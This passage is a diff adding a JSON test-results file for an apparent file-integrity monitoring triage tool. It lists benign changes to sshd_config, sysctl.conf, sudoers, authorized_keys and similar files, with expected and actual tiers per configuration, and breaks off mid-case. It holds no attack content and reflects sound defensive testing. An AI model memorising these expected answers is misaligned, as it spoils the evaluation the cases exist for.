@@ -1,0 +1,7795 @@
+[
+ {
+  "id": "B01",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "sshd_config: comment added",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 24.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.12
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 18.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.98
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 22.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 1.71
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 18.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.94
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B02",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "sshd_config: tabs/extra spaces/blank lines",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 25.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.54
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 22.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: whitespace/blank lines only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 1.16
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 25.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: whitespace/blank lines only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 1.48
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 24.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: whitespace/blank lines only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 1.37
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B03",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "sshd_config: commented-out line deleted",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.65
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 11.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.61
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.61
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B04",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "sysctl.conf: two independent keys reordered",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/sysctl.conf",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 19.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.44
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.45
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.43
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.42
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B05",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "sysctl.conf: comments and blank lines",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/sysctl.conf",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 18.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.34
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.49
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.39
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B06",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "monitor.py: comments added",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/opt/app/monitor.py",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 1.44
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 16.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 2.43
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 16.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 2.49
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 16.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 2.41
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B07",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "monitor.py: reformatted (quotes, line wrapping)",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/opt/app/monitor.py",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.4
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 16.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 2.57
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 16.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 2.41
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 16.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 2.35
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B08",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "backup.sh: comments edited/added",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/usr/local/bin/backup.sh",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.32
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 15.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.7
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 16.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.47
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.45
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B09",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "sudoers: comment added",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/sudoers",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 21.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.34
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 21.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.68
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 21.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.65
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 26.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.7
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B10",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "cron.d/backup: comment + spacing",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/cron.d/backup",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 21.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/backup",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.43
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 21.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/backup",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.88
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 21.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/backup",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.55
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 20.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/cron.d/backup",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.54
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B11",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "root authorized_keys: key comment renamed",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/root/.ssh/authorized_keys",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 13.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/root/.ssh/authorized_keys",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.33
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 12.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/root/.ssh/authorized_keys",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.4
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 12.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/root/.ssh/authorized_keys",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.34
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 13.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/root/.ssh/authorized_keys",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.31
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B12",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "hosts: comment added",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/hosts",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/hosts",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.35
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/hosts",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.44
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 16.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/hosts",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.37
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/hosts",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.44
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B13",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "pam.d/sshd: comment added",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/pam.d/sshd",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sshd",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.46
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 17.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sshd",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.45
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 13.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sshd",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.37
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/pam.d/sshd",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.41
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B14",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "sources.list: comment added",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/apt/sources.list",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 11.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/apt/sources.list",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 11.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/apt/sources.list",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 11.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/apt/sources.list",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.35
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 11.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/apt/sources.list",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.29
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B17",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "directory mtime changes only (temp file created and removed)",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh",
+      "dir": true
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.05
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.04
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 15.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.03
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 16.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.04
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B18",
+  "label": "benign",
+  "group": "cosmetic",
+  "desc": "touch sshd_config (mtime only)",
+  "expect": "suppress",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 13.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.28
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 13.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.11
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 12.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.09
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 12.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "no content or metadata change versus signed snapshot"
+        ],
+        "tier0": "",
+        "ms": 0.09
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B15",
+  "label": "benign",
+  "group": "digest",
+  "desc": "monitor.py: docstring edited",
+  "expect": "digest",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/opt/app/monitor.py",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.4
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 19.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "docstring_only (only docstrings changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.12
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 16.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "digest",
+        "why": [
+         "docstring_only (only docstrings changed) [default] -> digest"
+        ],
+        "tier0": "",
+        "ms": 2.78
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 16.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "digest",
+        "why": [
+         "docstring_only (only docstrings changed) [default] -> digest"
+        ],
+        "tier0": "",
+        "ms": 2.45
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B16",
+  "label": "benign",
+  "group": "digest",
+  "desc": "backup.sh: CRLF line-ending conversion",
+  "expect": "digest",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/usr/local/bin/backup.sh",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 21.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.42
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 18.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "alert",
+        "why": [
+         "line_endings (CRLF/LF conversion only) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.26
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 18.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "digest",
+        "why": [
+         "line_endings (CRLF/LF conversion only) [default] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.66
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 18.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "digest",
+        "why": [
+         "line_endings (CRLF/LF conversion only) [default] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.25
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B20",
+  "label": "benign",
+  "group": "digest",
+  "desc": "sshd ClientAliveInterval 300 -> 120",
+  "expect": "digest",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.28
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed clientaliveinterval '300' -> '120' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.71
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "digest",
+        "why": [
+         "changed clientaliveinterval '300' -> '120' [ssh-benign-tuning] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.75
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "digest",
+        "why": [
+         "changed clientaliveinterval '300' -> '120' [ssh-benign-tuning] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.75
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "B21",
+  "label": "benign",
+  "group": "digest",
+  "desc": "sysctl vm.swappiness 60 -> 10",
+  "expect": "digest",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/sysctl.conf",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.3
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "alert",
+        "why": [
+         "changed vm.swappiness '60' -> '10' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.32
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sysctl.conf",
+        "tier": "digest",
+        "why": [
+         "changed vm.swappiness '60' -> '10' [sysctl-benign-tuning] -> digest"
+        ],
+        "tier0": "",
+        "ms": 1.1
+       }
